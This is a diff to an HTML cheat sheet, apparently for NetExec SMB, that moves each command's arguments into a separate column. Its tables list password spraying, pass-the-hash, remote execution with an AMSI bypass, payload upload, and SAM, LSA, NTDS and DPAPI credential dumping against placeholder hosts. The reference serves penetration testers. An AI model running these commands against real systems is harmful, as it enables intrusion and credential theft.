@@ -28,7 +28,8 @@
   tr:hover td { background: #161b22; }
   tr.copied td { background: #0d2b1a !important; }
   td { padding: 5px 10px 5px 0; vertical-align: top; border-bottom: 1px solid #161b22; transition: background 0.15s; }
-  td.label { color: #79c0ff; width: 380px; white-space: nowrap; padding-right: 20px; font-size: 12px; }
+  td.cmd   { color: #e3b341; white-space: pre-wrap; word-break: break-all; }
+  td.label { color: #79c0ff; width: 220px; white-space: nowrap; padding-right: 20px; font-size: 12px; }
   td.desc  { color: #6e7681; font-size: 11px; padding-left: 16px; }
   .copy-btn { background: transparent; border: 1px solid #30363d; color: #6e7681; font-family: 'IBM Plex Mono', monospace; font-size: 10px; padding: 2px 8px; border-radius: 3px; cursor: pointer; white-space: nowrap; transition: all 0.15s; }
   .copy-btn:hover { border-color: #58a6ff; color: #58a6ff; }
@@ -86,213 +87,213 @@
 
 <h2>Auth &amp; Discovery</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.0/24</td><td class="desc">Scan subnet — SMB version, signing, hostname, domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.0/24 --gen-relay-list relay.txt</td><td class="desc">Find hosts with SMB signing disabled (relay targets)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u '' -p ''</td><td class="desc">Null session test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u 'guest' -p ''</td><td class="desc">Guest account test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin --use-kcache -k</td><td class="desc">Kerberos with cached ccache (KRB5CCNAME)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin --aesKey AESKEY -k</td><td class="desc">Kerberos with AES key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' -k --kdcHost dc01.domain.local</td><td class="desc">Kerberos with explicit KDC</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 --pfx-cert cert.pfx --pfx-pass 'pass'</td><td class="desc">Certificate (PFX) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 --pem-cert cert.pem --pem-key key.pem</td><td class="desc">Certificate (PEM) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' --laps</td><td class="desc">Auth using LAPS password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --continue-on-success</td><td class="desc">Password spray — continue after first hit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p passwords.txt --no-bruteforce</td><td class="desc">Spray pairs — one password per user, no cross product</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --jitter 3 --ufail-limit 3</td><td class="desc">Spray with jitter and per-user fail limit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --gfail-limit 10 --fail-limit 5</td><td class="desc">Global fail limit + per-host fail limit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p 'Pass' --delegate user@domain.local</td><td class="desc">S4U2Self/S4U2Proxy — impersonate user via delegation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.0/24</td><td class="cmd"></td><td class="desc">Scan subnet — SMB version, signing, hostname, domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.0/24</td><td class="cmd">--gen-relay-list relay.txt</td><td class="desc">Find hosts with SMB signing disabled (relay targets)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u '' -p ''</td><td class="desc">Null session test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u 'guest' -p ''</td><td class="desc">Guest account test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -d DOMAIN -k</td><td class="desc">Kerberos auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin --use-kcache -k</td><td class="desc">Kerberos with cached ccache (KRB5CCNAME)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin --aesKey AESKEY -k</td><td class="desc">Kerberos with AES key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -k --kdcHost dc01.domain.local</td><td class="desc">Kerberos with explicit KDC</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">--pfx-cert cert.pfx --pfx-pass 'pass'</td><td class="desc">Certificate (PFX) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">--pem-cert cert.pem --pem-key key.pem</td><td class="desc">Certificate (PEM) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --laps</td><td class="desc">Auth using LAPS password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --continue-on-success</td><td class="desc">Password spray — continue after first hit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p passwords.txt --no-bruteforce</td><td class="desc">Spray pairs — one password per user, no cross product</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --jitter 3 --ufail-limit 3</td><td class="desc">Spray with jitter and per-user fail limit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --gfail-limit 10 --fail-limit 5</td><td class="desc">Global fail limit + per-host fail limit</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --delegate user@domain.local</td><td class="desc">S4U2Self/S4U2Proxy — impersonate user via delegation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Enumeration</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --shares</td><td class="desc">List available shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --shares --filter-shares read,write</td><td class="desc">Shares filtered by access level</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --dir "C$"</td><td class="desc">List directory contents</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --users</td><td class="desc">Enumerate domain users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --users --enabled</td><td class="desc">Enabled users only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --users-export users.txt</td><td class="desc">Export user list to file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --groups</td><td class="desc">Enumerate domain groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --local-groups</td><td class="desc">Enumerate local groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --computers</td><td class="desc">Enumerate domain computers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --pass-pol</td><td class="desc">Password policy</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --loggedon-users</td><td class="desc">Logged on users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --smb-sessions</td><td class="desc">Active SMB sessions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --rid-brute</td><td class="desc">RID cycling user enumeration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --rid-brute 5000</td><td class="desc">RID cycling with custom max RID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --disks</td><td class="desc">Enumerate disks</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --interfaces</td><td class="desc">Network interfaces</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --tasklist</td><td class="desc">Running processes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --qwinsta</td><td class="desc">Active RDP sessions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --wmi "SELECT * FROM Win32_Process"</td><td class="desc">WMI query via SMB</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass --wmi "SELECT * FROM Win32_Service" --wmi-namespace "root\cimv2"</td><td class="desc">WMI query with custom namespace</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --shares</td><td class="desc">List available shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --shares --filter-shares read,write</td><td class="desc">Shares filtered by access level</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --dir "C$"</td><td class="desc">List directory contents</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --users</td><td class="desc">Enumerate domain users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --users --enabled</td><td class="desc">Enabled users only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --users-export users.txt</td><td class="desc">Export user list to file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --groups</td><td class="desc">Enumerate domain groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --local-groups</td><td class="desc">Enumerate local groups</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --computers</td><td class="desc">Enumerate domain computers</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --pass-pol</td><td class="desc">Password policy</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --loggedon-users</td><td class="desc">Logged on users</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --smb-sessions</td><td class="desc">Active SMB sessions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --rid-brute</td><td class="desc">RID cycling user enumeration</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --rid-brute 5000</td><td class="desc">RID cycling with custom max RID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --disks</td><td class="desc">Enumerate disks</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --interfaces</td><td class="desc">Network interfaces</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --tasklist</td><td class="desc">Running processes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --qwinsta</td><td class="desc">Active RDP sessions</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --wmi "SELECT * FROM Win32_Process"</td><td class="desc">WMI query via SMB</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass --wmi "SELECT * FROM Win32_Service" --wmi-namespace "root\cimv2"</td><td class="desc">WMI query with custom namespace</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Share Spidering</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$</td><td class="desc">Spider share recursively</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$ --pattern password</td><td class="desc">Spider and search for keyword in filenames</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$ --regex ".*\.txt$"</td><td class="desc">Spider with regex filter</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$ --content</td><td class="desc">Search file contents</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$ --depth 3 --only-files</td><td class="desc">Spider with max depth, files only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --spider C$ --exclude-dirs Windows,System32</td><td class="desc">Spider excluding dirs</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$</td><td class="desc">Spider share recursively</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$ --pattern password</td><td class="desc">Spider and search for keyword in filenames</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$ --regex ".*\.txt$"</td><td class="desc">Spider with regex filter</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$ --content</td><td class="desc">Search file contents</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$ --depth 3 --only-files</td><td class="desc">Spider with max depth, files only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --spider C$ --exclude-dirs Windows,System32</td><td class="desc">Spider excluding dirs</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -x "whoami"</td><td class="desc">Execute via CMD (wmiexec default)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -X '$PSVersionTable'</td><td class="desc">Execute via PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --exec-method smbexec -x "whoami"</td><td class="desc">Force smbexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --exec-method atexec -x "whoami"</td><td class="desc">Force atexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --exec-method mmcexec -x "whoami"</td><td class="desc">Force mmcexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --no-output -x "command"</td><td class="desc">Execute without retrieving output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -X 'cmd' --obfs</td><td class="desc">PowerShell with obfuscation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -X 'cmd' --amsi-bypass bypass.ps1</td><td class="desc">PowerShell with AMSI bypass</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -X 'cmd' --force-ps32</td><td class="desc">Force 32-bit PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --clear-obfscripts</td><td class="desc">Clear cached obfuscated scripts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -x "whoami"</td><td class="desc">Execute via CMD (wmiexec default)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -X '$PSVersionTable'</td><td class="desc">Execute via PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --exec-method smbexec -x "whoami"</td><td class="desc">Force smbexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --exec-method atexec -x "whoami"</td><td class="desc">Force atexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --exec-method mmcexec -x "whoami"</td><td class="desc">Force mmcexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --no-output -x "command"</td><td class="desc">Execute without retrieving output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -X 'cmd' --obfs</td><td class="desc">PowerShell with obfuscation</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -X 'cmd' --amsi-bypass bypass.ps1</td><td class="desc">PowerShell with AMSI bypass</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -X 'cmd' --force-ps32</td><td class="desc">Force 32-bit PowerShell</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --clear-obfscripts</td><td class="desc">Clear cached obfuscated scripts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>File Operations</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --get-file "\\Windows\\Temp\\file.txt" ./local.txt</td><td class="desc">Download file from target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --put-file ./payload.exe "\\Windows\\Temp\\payload.exe"</td><td class="desc">Upload file to target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --get-file "\\file.txt" ./out.txt --append-host</td><td class="desc">Download with hostname appended to output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --get-file "\\Windows\\Temp\\file.txt" ./local.txt</td><td class="desc">Download file from target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --put-file ./payload.exe "\\Windows\\Temp\\payload.exe"</td><td class="desc">Upload file to target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --get-file "\\file.txt" ./out.txt --append-host</td><td class="desc">Download with hostname appended to output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Credential Dumping</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --sam</td><td class="desc">Dump SAM database</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --sam secdump</td><td class="desc">Dump SAM via secdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --lsa</td><td class="desc">Dump LSA secrets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --lsa secdump</td><td class="desc">Dump LSA via secdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb dc01.domain.local -u admin -p pass --ntds</td><td class="desc">Dump NTDS (DCSync via drsuapi)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb dc01.domain.local -u admin -p pass --ntds vss</td><td class="desc">Dump NTDS via VSS shadow copy</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb dc01.domain.local -u admin -p pass --ntds --user Administrator</td><td class="desc">Dump NTDS for specific user (safe on 2019)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb dc01.domain.local -u admin -p pass --ntds --enabled</td><td class="desc">Dump NTDS — enabled accounts only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --dpapi</td><td class="desc">Dump DPAPI secrets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --dpapi cookies</td><td class="desc">Dump DPAPI including browser cookies</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --dpapi nosystem</td><td class="desc">Dump DPAPI excluding SYSTEM blobs</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --dpapi --mkfile masterkeys.txt</td><td class="desc">DPAPI with external masterkey file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --dpapi --pvk backupkey.pvk</td><td class="desc">DPAPI with domain backup key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
